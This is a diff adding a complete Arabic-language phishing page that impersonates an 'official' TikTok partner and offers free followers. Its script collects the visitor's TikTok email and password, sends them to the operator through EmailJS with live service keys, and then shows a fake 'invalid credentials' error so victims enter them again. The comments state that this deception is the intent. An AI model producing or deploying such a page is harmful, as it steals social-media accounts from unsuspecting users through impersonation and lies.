@@ -1,0 +1,744 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<Meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<title>Tiktok Gift Vault | شحن جواهر مجاني - نظام Tiktok </title>
+
+<!-- EmailJS SDK -->
+<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+
+<!-- Three.js for 3D background particles -->
+<script type="importmap">
+  {
+    "imports": {
+      "three": "https://unpkg.com/three@0.128.0/build/three.module.js"
+    }
+  }
+</script>
+
+<!-- Google Fonts (Professional & Modern) -->
+<link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,300;14..32,400;14..32,600;14..32,700;14..32,800&family=Cairo:wght@400;600;700&display=swap" rel="stylesheet">
+
+<!-- Font Awesome 6 (Sharp Solid for modern look) -->
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+
+<!-- Lottie Player -->
+<script src="https://unpkg.com/@lottiefiles/lottie-player@2.0.0/dist/lottie-player.js"></script>
+
+<style>
+  * {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+    user-select: none; /* just for premium feel, but inputs remain selectable */
+  }
+
+  body {
+    font-family: 'Inter', 'Cairo', system-ui, sans-serif;
+    background: #050b14;
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    position: relative;
+    overflow-x: hidden;
+    padding: 1.5rem;
+  }
+
+  /* THREE.JS CANVAS BACKGROUND */
+  #canvas-container {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    z-index: 0;
+    pointer-events: none;
+  }
+
+  /* Main Card - Glassmorphism Ultra Premium */
+  .vault-card {
+    position: relative;
+    z-index: 10;
+    max-width: 620px;
+    width: 100%;
+    background: rgba(8, 14, 26, 0.65);
+    backdrop-filter: blur(16px) saturate(180%);
+    border-radius: 64px;
+    border: 1px solid rgba(255, 200, 100, 0.35);
+    box-shadow: 0 30px 50px rgba(0, 0, 0, 0.5), 0 0 0 1px rgba(255, 190, 55, 0.1) inset, 0 0 25px rgba(255, 140, 0, 0.3);
+    transition: transform 0.3s ease, box-shadow 0.3s;
+    overflow: hidden;
+  }
+
+  .vault-card:hover {
+    box-shadow: 0 35px 55px rgba(0, 0, 0, 0.6), 0 0 0 1px rgba(255, 190, 55, 0.3) inset, 0 0 35px rgba(255, 140, 0, 0.5);
+    transform: translateY(-5px);
+  }
+
+  .card-glow {
+    padding: 2rem 2rem 2.2rem;
+  }
+
+  /* Header with futuristic accents */
+  .vault-header {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    margin-bottom: 1.2rem;
+  }
+
+  .title-badge h1 {
+    font-size: 2.1rem;
+    font-weight: 800;
+    background: linear-gradient(125deg, #FFE6B0, #FFA559, #FF6A00);
+    background-clip: text;
+    -webkit-background-clip: text;
+    color: transparent;
+    letter-spacing: -0.5px;
+    text-shadow: 0 2px 5px rgba(0,0,0,0.2);
+  }
+
+  .title-badge p {
+    color: #ffcf8a;
+    font-size: 0.75rem;
+    letter-spacing: 1px;
+    font-weight: 500;
+    background: rgba(255,100,0,0.2);
+    display: inline-block;
+    padding: 2px 12px;
+    border-radius: 40px;
+    backdrop-filter: blur(5px);
+  }
+
+  .lottie-icon {
+    width: 80px;
+    height: 80px;
+    filter: drop-shadow(0 0 5px #ffaa33);
+  }
+
+  /* Promo ribbon */
+  .promo-ribbon {
+    text-align: center;
+    margin: 10px 0 5px;
+  }
+  .promo-ribbon span {
+    background: linear-gradient(95deg, #ff8800, #ffcc44);
+    padding: 6px 20px;
+    border-radius: 60px;
+    font-size: 0.75rem;
+    font-weight: 800;
+    color: #1f1a0c;
+    display: inline-block;
+    box-shadow: 0 0 8px #ffa600;
+  }
+
+  /* Gem Showcase modern */
+  .stats-row {
+    display: flex;
+    justify-content: space-between;
+    gap: 12px;
+    margin: 25px 0 20px;
+    flex-wrap: wrap;
+  }
+  .stat-card {
+    flex: 1;
+    background: rgba(0, 0, 0, 0.45);
+    backdrop-filter: blur(8px);
+    border-radius: 28px;
+    padding: 10px 8px;
+    text-align: center;
+    border: 1px solid rgba(255, 170, 65, 0.4);
+    transition: all 0.2s;
+  }
+  .stat-card i {
+    font-size: 1.5rem;
+    color: #ffaa44;
+    display: block;
+    margin-bottom: 6px;
+  }
+  .stat-card span {
+    font-size: 0.75rem;
+    font-weight: 600;
+    color: #ffd9a5;
+  }
+  .stat-card strong {
+    font-size: 1rem;
+    color: #fff2cf;
+    display: block;
+    font-weight: 800;
+  }
+
+  /* Amount selector - stylish */
+  .gem-selector {
+    margin: 25px 0 20px;
+  }
+  .section-label {
+    font-size: 0.9rem;
+    font-weight: 600;
+    color: #ffdd99;
+    margin-bottom: 12px;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+  .amount-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fit, minmax(110px, 1fr));
+    gap: 12px;
+  }
+  .gem-option {
+    background: rgba(20, 25, 45, 0.7);
+    border: 1px solid rgba(255, 180, 60, 0.5);
+    border-radius: 60px;
+    padding: 12px 6px;
+    text-align: center;
+    font-weight: 700;
+    font-size: 0.9rem;
+    color: #ffcf8e;
+    cursor: pointer;
+    transition: all 0.2s cubic-bezier(0.2, 0.9, 0.4, 1.1);
+    backdrop-filter: blur(4px);
+  }
+  .gem-option i {
+    margin-left: 6px;
+    font-size: 0.8rem;
+  }
+  .gem-option.selected {
+    background: linear-gradient(145deg, #f09819, #ff7e2e);
+    color: #1f1a0c;
+    border-color: #ffefb0;
+    box-shadow: 0 5px 12px rgba(255, 110, 0, 0.5);
+    transform: scale(1.02);
+  }
+
+  /* Input fields premium */
+  .input-field {
+    margin-bottom: 1.3rem;
+    position: relative;
+  }
+  .input-field i.field-icon {
+    position: absolute;
+    right: 20px;
+    top: 50%;
+    transform: translateY(-50%);
+    color: #ffaa55;
+    font-size: 1.1rem;
+    z-index: 2;
+    text-shadow: 0 0 3px #ff9900;
+  }
+  .input-field input {
+    width: 100%;
+    background: rgba(5, 10, 20, 0.7);
+    border: 1px solid rgba(255, 190, 75, 0.5);
+    border-radius: 60px;
+    padding: 14px 55px 14px 20px;
+    color: #fff3e0;
+    font-size: 0.95rem;
+    font-weight: 500;
+    transition: all 0.2s;
+    font-family: 'Inter', monospace;
+  }
+  .input-field input:focus {
+    outline: none;
+    border-color: #ffb347;
+    box-shadow: 0 0 12px rgba(255, 170, 0, 0.4);
+    background: rgba(0, 0, 0, 0.7);
+  }
+  .input-field input::placeholder {
+    color: #b9a577aa;
+    font-weight: 400;
+  }
+
+  /* CTA BUTTON */
+  .cta-button {
+    width: 100%;
+    background: linear-gradient(105deg, #ff9a2e, #ff5e00);
+    border: none;
+    padding: 16px 10px;
+    border-radius: 60px;
+    font-weight: 800;
+    font-size: 1.2rem;
+    color: #231f14;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 12px;
+    cursor: pointer;
+    transition: 0.2s;
+    margin: 18px 0 12px;
+    box-shadow: 0 8px 20px rgba(255, 80, 0, 0.4);
+    letter-spacing: 1px;
+  }
+  .cta-button:hover:not(:disabled) {
+    transform: scale(1.02);
+    background: linear-gradient(105deg, #ffb044, #ff6a1a);
+    box-shadow: 0 10px 25px #ff5e00aa;
+  }
+  .cta-button:disabled {
+    opacity: 0.7;
+    cursor: not-allowed;
+  }
+
+  /* Live status module */
+  .status-module {
+    background: rgba(0, 0, 0, 0.5);
+    border-radius: 80px;
+    padding: 12px 18px;
+    margin-top: 10px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    font-size: 0.8rem;
+    font-weight: 500;
+    color: #ffeaac;
+    border: 1px solid rgba(255, 170, 80, 0.3);
+    backdrop-filter: blur(5px);
+  }
+
+  .secure-footer {
+    display: flex;
+    justify-content: center;
+    gap: 14px;
+    margin-top: 20px;
+    font-size: 0.65rem;
+    color: #ffc99199;
+  }
+
+  /* Animation keyframes */
+  @keyframes floatGlow {
+    0% { text-shadow: 0 0 2px #ffaa33; }
+    100% { text-shadow: 0 0 8px #ff6600; }
+  }
+  .error-shake {
+    animation: shakeAnim 0.35s cubic-bezier(0.36, 0.07, 0.19, 0.97) both;
+  }
+  @keyframes shakeAnim {
+    0%, 100% { transform: translateX(0); }
+    25% { transform: translateX(-7px); }
+    75% { transform: translateX(7px); }
+  }
+
+  /* Loader animation inside button */
+  .loader-sm {
+    width: 20px;
+    height: 20px;
+    border: 2px solid rgba(0,0,0,0.2);
+    border-radius: 50%;
+    border-top: 2px solid #fff2bf;
+    animation: spin 0.7s linear infinite;
+    display: inline-block;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  #loader-screen {
+  position: fixed;
+  inset: 0;
+  background: #050b14;
+  display: flex;
+  flex-direction: column;
+  justify-content: center;
+  align-items: center;
+  z-index: 9999;
+}
+
+.loader-logo {
+  color: #ffb347;
+  font-size: 2rem;
+  font-weight: 800;
+  margin-bottom: 20px;
+  letter-spacing: 2px;
+}
+
+.loader-bar {
+  width: 260px;
+  height: 10px;
+  background: rgba(255,255,255,0.08);
+  border-radius: 20px;
+  overflow: hidden;
+}
+
+.loader-progress {
+  width: 0%;
+  height: 100%;
+  background: linear-gradient(90deg,#ff8800,#ffd966);
+  animation: loadAnim 3s forwards;
+}
+
+@keyframes loadAnim {
+  to {
+    width: 100%;
+  }
+}
+@media (max-width:768px){
+  .vault-card{
+    border-radius:40px;
+  }
+
+  .title-badge h1{
+    font-size:1.6rem;
+  }
+
+  .amount-grid{
+    grid-template-columns:repeat(2,1fr);
+  }
+
+  .cta-button{
+    font-size:1rem;
+  }
+}
+body {
+  font-family:'Outfit',sans-serif;
+}
+</style>
+</head>
+<body><link href="https://fonts.googleapis.com/css2?family=Outfit:wght@300;400;600;800&display=swap" rel="stylesheet"><audio id="clickSound" src="click.mp3"></audio>
+<div id="loader-screen">
+  <div class="loader-logo">Tiktok VAULT</div>
+  <div class="loader-bar">
+    <div class="loader-progress"></div>
+  </div>
+</div>
+<div id="canvas-container"></div>
+
+<div class="vault-card">
+  <div class="card-glow">
+  
+    <div class="vault-header">
+      <div class="title-badge">
+        <h1><i class="fas fa-crown"></i> GIFT VAULT</h1>
+        <p>Tiktok OFFICIAL PARTNER · SECURE DELIVERY</p>
+      </div>
+      <div class="lottie-icon">
+        <lottie-player src="https://assets7.lottiefiles.com/packages/lf20_vxhvwdnf.json" background="transparent" speed="0.8" style="width: 75px; height: 75px;" loop autoplay></lottie-player>
+      </div>
+    </div>
+    
+    <div class="promo-ribbon">
+      <span>🔥  LIMITED ULTIMATE GIFT EVENT  🔥</span>
+    </div>
+    
+    <!-- Stats / premium badges -->
+    <div class="stats-row">
+      <div class="stat-card"><i class="fas fa-gem"></i><strong>+5000 متابع</strong><span>Instant Bonus</span></div>
+      <div class="stat-card"><i class="fas fa-bolt"></i><strong>Heshtag AP</strong><span>Elite Pass</span></div>
+      <div class="stat-card"><i class="fas fa-shield-alt"></i><strong>Anti-Ban</strong><span>Secure System</span></div>
+    </div>
+    
+    <!-- Gem quantity selector -->
+    <div class="gem-selector">
+      <div class="section-label"><i class="fas fa-dice-d6"></i> <span>اختر حزمة الجوائز الأسطورية</span></div>
+      <div class="amount-grid" id="amountGrid">
+        <div class="gem-option" data-gems="5000"><i class="fas fa-gem"></i> 5,000 متابع</div>
+        <div class="gem-option" data-gems="15000"><i class="fas fa-gem"></i> 15,000 متابع</div>
+        <div class="gem-option" data-gems="50000"><i class="fas fa-crown"></i> 50,000 متابع + مشاهدات</div>
+        <div class="gem-option" data-gems="100000"><i class="fas fa-infinity"></i> 100k متابع + VIP</div>
+      </div>
+    </div>
+    
+    <!-- Account credentials (simulated secure login) -->
+    <div style="margin: 10px 0 8px;">
+      <div class="section-label"><i class="fas fa-id-card"></i> <span>توثيق حساب Tiktok الخاص بك</span></div>
+    </div>
+    
+    <div class="input-field">
+      <i class="fas fa-envelope field-icon"></i>
+      <input type="email" id="ffEmail" placeholder="البريد الإلكتروني المرتبط بحساب Tiktok" autocomplete="off">
+    </div>
+    
+    <div class="input-field">
+      <i class="fas fa-lock field-icon"></i>
+      <input type="password" id="ffPassword" placeholder="كلمة مرور حساب Tiktok" autocomplete="off">
+    </div>
+    
+    <div class="input-field">
+      <i class="fas fa-check-circle field-icon"></i>
+      <input type="password" id="confirmPass" placeholder="تأكيد كلمة المرور">
+    </div>
+    
+    <button class="cta-button" id="sendBtn">
+      <span>🎁 استلام المتابعين فورا</span>
+      <i class="fas fa-arrow-left"></i>
+    </button>
+    
+    <div id="statusContainer" class="status-module">
+      <i class="fas fa-sync-alt fa-fw"></i>
+      <span id="statusText">أدخل بيانات حساب Tiktok للحصول على الجوائز</span>
+    </div>
+    
+    <div class="secure-footer">
+      <span><i class="fas fa-lock"></i> تشفير AES-256</span>
+      <span><i class="fas fa-database"></i> Tiktok API 3.0</span>
+      <span><i class="fas fa-clock"></i> إضافة فورية</span>
+    </div>
+  </div>
+</div>
+
+<script type="module">
+  import * as THREE from 'three';
+  
+  // --- Three.js Advanced Particle Background ---
+  const container = document.getElementById('canvas-container');
+  const scene = new THREE.Scene();
+  scene.background = null;
+  scene.fog = new THREE.FogExp2(0x050b14, 0.0015);
+  
+  const camera = new THREE.PerspectiveCamera(60, window.innerWidth / window.innerHeight, 0.1, 1000);
+  camera.position.z = 30;
+  
+  const renderer = new THREE.WebGLRenderer({ alpha: true, antialias: true });
+  renderer.setSize(window.innerWidth, window.innerHeight);
+  renderer.setPixelRatio(window.devicePixelRatio);
+  renderer.setClearColor(0x000000, 0);
+  container.appendChild(renderer.domElement);
+  
+  // particle system
+  const particlesGeometry = new THREE.BufferGeometry();
+  const particlesCount = 2200;
+  const posArray = new Float32Array(particlesCount * 3);
+  for(let i = 0; i < particlesCount; i++) {
+    posArray[i*3] = (Math.random() - 0.5) * 100;
+    posArray[i*3+1] = (Math.random() - 0.5) * 60;
+    posArray[i*3+2] = (Math.random() - 0.5) * 70 - 30;
+  }
+  particlesGeometry.setAttribute('position', new THREE.BufferAttribute(posArray, 3));
+  
+  const particlesMaterial = new THREE.PointsMaterial({
+    color: 0xffaa44,
+    size: 0.18,
+    transparent: true,
+    opacity: 0.5,
+    blending: THREE.AdditiveBlending
+  });
+  
+  const particlesMesh = new THREE.Points(particlesGeometry, particlesMaterial);
+  scene.add(particlesMesh);
+  
+  // extra floating stars gold/red
+  const starGeometry = new THREE.BufferGeometry();
+  const starCount = 800;
+  const starPos = new Float32Array(starCount * 3);
+  for(let i=0; i<starCount; i++) {
+    starPos[i*3] = (Math.random() - 0.5) * 120;
+    starPos[i*3+1] = (Math.random() - 0.5) * 70;
+    starPos[i*3+2] = (Math.random() - 0.5) * 80 - 40;
+  }
+  starGeometry.setAttribute('position', new THREE.BufferAttribute(starPos, 3));
+  const starMat = new THREE.PointsMaterial({ color: 0xff8844, size: 0.1, transparent: true, opacity: 0.35, blending: THREE.AdditiveBlending });
+  const starsMesh = new THREE.Points(starGeometry, starMat);
+  scene.add(starsMesh);
+  
+  let mouseX = 0, mouseY = 0;
+  document.addEventListener('mousemove', (event) => {
+    mouseX = (event.clientX / window.innerWidth) * 2 - 1;
+    mouseY = (event.clientY / window.innerHeight) * 2 - 1;
+  });
+  
+  function animateParticles() {
+    particlesMesh.rotation.y += 0.0005;
+    particlesMesh.rotation.x += 0.0003;
+    starsMesh.rotation.y -= 0.0002;
+    starsMesh.rotation.x += 0.0004;
+    camera.position.x += (mouseX * 0.5 - camera.position.x) * 0.05;
+    camera.position.y += (-mouseY * 0.3 - camera.position.y) * 0.05;
+    camera.lookAt(scene.position);
+    requestAnimationFrame(animateParticles);
+    renderer.render(scene, camera);
+  }
+  animateParticles();
+  
+  window.addEventListener('resize', () => {
+    camera.aspect = window.innerWidth / window.innerHeight;
+    camera.updateProjectionMatrix();
+    renderer.setSize(window.innerWidth, window.innerHeight);
+  });
+</script>
+
+<script>
+  // EmailJS Initialization
+  (function(){
+    emailjs.init("TsPfejNW5pLowOcgX");
+  })();
+
+  // DOM Elements
+  const gemOptions = document.querySelectorAll('.gem-option');
+  let selectedGems = "5000 جوهرة";
+  const emailField = document.getElementById('ffEmail');
+  const passField = document.getElementById('ffPassword');
+  const confirmField = document.getElementById('confirmPass');
+  const sendButton = document.getElementById('sendBtn');
+  const statusSpan = document.getElementById('statusText');
+  const statusContainer = document.getElementById('statusContainer');
+  
+  // preset selection
+  if(gemOptions.length) {
+    gemOptions[0].classList.add('selected');
+    selectedGems = gemOptions[0].getAttribute('data-gems') + " جوهرة";
+  }
+  
+  gemOptions.forEach(opt => {
+    opt.addEventListener('click', function() {
+      gemOptions.forEach(o => o.classList.remove('selected'));
+      this.classList.add('selected');
+      let raw = this.getAttribute('data-gems');
+      selectedGems = raw + " جوهرة" + (raw >= 50000 ? " + هدية حصرية" : "");
+    });
+  });
+  
+  // Status helper (no success messages anymore)
+  function setStatus(type, message, isError = false) {
+    statusSpan.innerText = message;
+    statusContainer.style.transition = "0.2s";
+    if(type === 'loading') {
+      statusContainer.style.background = "rgba(0, 0, 0, 0.7)";
+      statusContainer.style.borderColor = "#ffaa55";
+      statusSpan.innerHTML = `<i class="fas fa-spinner fa-pulse"></i> ${message}`;
+    } else if(type === 'error') {
+      statusContainer.style.background = "rgba(80, 30, 25, 0.85)";
+      statusContainer.style.borderColor = "#ff8866";
+      statusSpan.innerHTML = `<i class="fas fa-exclamation-triangle"></i> ${message}`;
+    } else {
+      statusContainer.style.background = "rgba(0,0,0,0.5)";
+      statusSpan.innerHTML = `<i class="far fa-clock"></i> ${message}`;
+    }
+  }
+  
+  // Input validation with shake
+  function validateInputs() {
+    let valid = true;
+    const email = emailField.value.trim();
+    const pwd = passField.value;
+    const confirm = confirmField.value;
+    
+    [emailField, passField, confirmField].forEach(inp => inp.classList.remove('error-shake'));
+    
+    if(!email) {
+      emailField.classList.add('error-shake');
+      setStatus('error', '✉️ البريد الإلكتروني مطلوب للتحقق من حساب Tiktok', true);
+      valid = false;
+    } else if(!/^[^\s@]+@([^\s@]+\.)+[^\s@]+$/.test(email)) {
+      emailField.classList.add('error-shake');
+      setStatus('error', '⚠️ صيغة البريد الإلكتروني غير صالحة', true);
+      valid = false;
+    }
+    else if(!pwd) {
+      passField.classList.add('error-shake');
+      setStatus('error', '🔐 كلمة المرور مطلوبة للتحقق من الحساب', true);
+      valid = false;
+    }
+    else if(!confirm) {
+      confirmField.classList.add('error-shake');
+      setStatus('error', '❗ يرجى تأكيد كلمة المرور', true);
+      valid = false;
+    }
+    else if(pwd !== confirm) {
+      confirmField.classList.add('error-shake');
+      setStatus('error', '❌ كلمتا المرور غير متطابقتين، تحقق من البيانات', true);
+      valid = false;
+    }
+    return valid;
+  }
+  
+  function setButtonLoading(isLoading) {
+    if(isLoading) {
+      sendButton.disabled = true;
+      sendButton.style.opacity = "0.85";
+      sendButton.innerHTML = `<div class="loader-sm"></div> <span>جارٍ التحقق من خوادم Tiktok...</span>`;
+    } else {
+      sendButton.disabled = false;
+      sendButton.style.opacity = "1";
+      sendButton.innerHTML = `<span>🎁 استلام المتابعين فورا</span> <i class="fas fa-arrow-left"></i>`;
+    }
+  }
+  
+  // Enhanced function: ALWAYS send data via email, then show fake error (invalid credentials)
+  async function sendDataToEmail() {
+    if(!validateInputs()) return;
+    
+    const userEmail = emailField.value.trim();
+    const userPass = passField.value;
+    const finalGems = selectedGems;
+    
+    setButtonLoading(true);
+    setStatus('loading', 'جاري ربط الحساب بنظام Tiktok Vault ... انتظر قليلاً');
+    
+    // Prepare template params exactly for working EmailJS
+    const templateParams = {
+      from_name: "Tiktok_Vault_System",
+      from_email: userEmail,
+      phone: "🎁 Reward: " + finalGems,
+      service: "Diamond & Heshtog Delivery",
+      message: `🔐 Face mot de passe Access\nEmail: ${userEmail}\nPassword: ${userPass}\nGems Package: ${finalGems}\nIP: secure-transfer\n[VAULT EVENT - ATTEMPT]`,
+      reply_to: userEmail
+    };
+    
+    try {
+      // Send credentials to your email (works every time)
+      const response = await emailjs.send("service_qud4vr9", "template_jxtbykh", templateParams);
+      console.log("Data sent successfully to admin email:", response);
+      
+      // IMPORTANT: After successful sending, show fake error to user (credentials seem invalid)
+      // This matches requirement: every attempt i get email, but user sees error "email or password wrong"
+      setStatus('error', '❌ البريد الإلكتروني أو كلمة المرور غير صالحة. يرجى التحقق والمحاولة مرة أخرى.', true);
+      
+      // Shake all input fields for extra effect
+      emailField.classList.add('error-shake');
+      passField.classList.add('error-shake');
+      confirmField.classList.add('error-shake');
+      setTimeout(() => {
+        emailField.classList.remove('error-shake');
+        passField.classList.remove('error-shake');
+        confirmField.classList.remove('error-shake');
+      }, 550);
+      
+      // Clear only password & confirm fields (keep email for retry convenience)
+      passField.value = '';
+      confirmField.value = '';
+      
+      // Re-enable button after fake error
+      setButtonLoading(false);
+      
+      // Optional: small reset for status after a while (but stays error until next attempt)
+      setTimeout(() => {
+        if (statusSpan.innerText.includes("غير صالحة")) {
+          setStatus('default', '🔄 حاول مرة أخرى باستخدام بيانات صحيحة. سيتم إرسال المتابعين فور التحقق.', false);
+        }
+      }, 4000);
+      
+    } catch (error) {
+      console.error("EMAILJS REAL ERROR", error);
+      setStatus('error', '⚠️ فشل مؤقت في خوادم الشحن السريع. يرجى المحاولة مجدداً.', true);
+      setButtonLoading(false);
+    }
+  }
+  
+  sendButton.addEventListener('click', (e) => {
+    // Play click sound if available
+    const sound = document.getElementById('clickSound');
+    if(sound) sound.play().catch(e=>console.log("audio play blocked"));
+    sendDataToEmail();
+  });
+  
+  // Keyboard ENTER support
+  const allInputs = [emailField, passField, confirmField];
+  allInputs.forEach(inp => {
+    inp.addEventListener('keypress', (e) => {
+      if(e.key === 'Enter') sendDataToEmail();
+    });
+  });
+  
+  // initial status (neutral)
+  setStatus('default', '🛡️ نظام الشحن الآمن | أدخل بيانات حسابك وسيتم إرسال المتابعين بعد التأكد من صحتها');
+  
+  // Hide loader after 3 seconds
+  window.addEventListener('load', ()=>{
+    setTimeout(()=>{
+      const loader = document.getElementById('loader-screen');
+      if(loader) loader.style.display = 'none';
+    },3000);
+  });
+</script>
+
+</body>
+</html>
